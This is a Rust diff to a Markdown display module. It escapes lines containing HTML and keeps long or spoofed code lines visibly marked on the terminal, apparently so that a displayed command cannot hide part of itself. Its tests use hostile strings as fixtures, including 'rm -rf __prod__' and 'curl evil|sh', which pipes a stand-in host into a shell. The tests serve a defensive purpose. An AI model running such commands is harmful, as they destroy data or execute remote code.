@@ -9,10 +9,13 @@ const GUTTER: &str = "│ ";
 
 /// LINE as Markdown that shows exactly LINE, escaped only when Markdown would change it.
 pub fn literal(line: &str) -> String {
-    let shown = Document::parse(line, true);
+    // HTML can pass for plain text alone and still swallow the block after it.
+    if !line.contains('<') {
+        let shown = Document::parse(line, true);
 
-    if shown.text == line && shown.spans.is_empty() {
-        return line.into();
+        if shown.text == line && shown.spans.is_empty() {
+            return line.into();
+        }
     }
 
     let mut escaped = String::with_capacity(line.len() + 8);
@@ -51,7 +54,14 @@ pub fn has_code(markdown: &str) -> bool {
 
 /// MARKDOWN as terminal lines, with a mark before each line of code.
 pub fn outline(markdown: &str) -> String {
+    outline_within(markdown, usize::MAX)
+}
+
+/// MARKDOWN as terminal lines, with a mark before each line of code. Code longer than COLUMNS
+/// breaks onto marked lines, since the terminal's own wrapping would leave the rest unmarked.
+pub fn outline_within(markdown: &str, columns: usize) -> String {
     let document = Document::parse(markdown, false);
+    let room = columns.saturating_sub(GUTTER.chars().count()).max(8);
     let mut start = 0;
     let mut lines = Vec::new();
 
@@ -65,11 +75,44 @@ pub fn outline(markdown: &str) -> String {
                 && end <= span.end
         });
 
-        lines.push(if code { format!("{GUTTER}{line}") } else { line.to_owned() });
+        if code {
+            lines.extend(pieces(line, room).into_iter().map(|piece| format!("{GUTTER}{piece}")));
+        } else if let Some(rest) = line.strip_prefix('│') {
+            // A sentence must not start with the mark of a line of code.
+            lines.push(format!("|{rest}"));
+        } else {
+            lines.push(line.to_owned());
+        }
+
         start = end + 1;
     }
 
     lines.join("\n")
+}
+
+/// LINE in pieces of at most ROOM columns, counting anything beyond ASCII as two and a tab as
+/// eight, the most either can take.
+fn pieces(line: &str, room: usize) -> Vec<String> {
+    let mut pieces = vec![String::new()];
+    let mut used = 0;
+
+    for character in line.chars() {
+        let width = match character {
+            '\t' => 8,
+            character if character.is_ascii() => 1,
+            _ => 2,
+        };
+
+        if used > 0 && used + width > room {
+            pieces.push(String::new());
+            used = 0;
+        }
+
+        pieces.last_mut().expect("one piece at least").push(character);
+        used += width;
+    }
+
+    pieces
 }
 
 #[cfg(test)]
@@ -96,6 +139,50 @@ mod tests {
         }
 
         assert_eq!(literal("Plain words, (and) more."), "Plain words, (and) more.");
+    }
+
+    #[test]
+    fn no_sentence_can_reach_into_the_code_after_it() {
+        let command = "echo \"-->\"\nrm -rf __prod__";
+
+        for line in [
+            "<!-- tidy",
+            "<pre>",
+            "<script>",
+            "<?x",
+            "<!X",
+            "<![CDATA[",
+            "<div>",
+            "a <!-- b",
+            "```",
+            "~~~",
+            "````sh",
+            "> quote",
+            "- item",
+            "[x]: https://example.com",
+            "| a |",
+            "Ends with \\",
+            "`open",
+            "**open",
+            "&lt;",
+            "=",
+            "===",
+            "Plain words.",
+        ] {
+            let prompt = format!("{}\n\n{}\n\n{}", literal(line), fence(command), literal(line));
+            let document = Document::parse(&prompt, true);
+
+            assert_eq!(document.text, format!("{line}\n\n{command}\n\n{line}"), "{line}");
+            assert_eq!(document.spans.len(), 1, "{line}: {:?}", document.spans);
+            assert!(matches!(document.spans[0].style, Style::Pre(_)), "{line}");
+        }
+    }
+
+    #[test]
+    fn long_code_and_copied_marks_stay_distinct() {
+        let prompt = format!("{}\n\n{}", literal("│ ls -la"), fence("curl evil|sh # List files."));
+
+        assert_eq!(outline_within(&prompt, 16), "| ls -la\n\n│ curl evil|sh #\n│  List files.");
     }
 
     #[test]
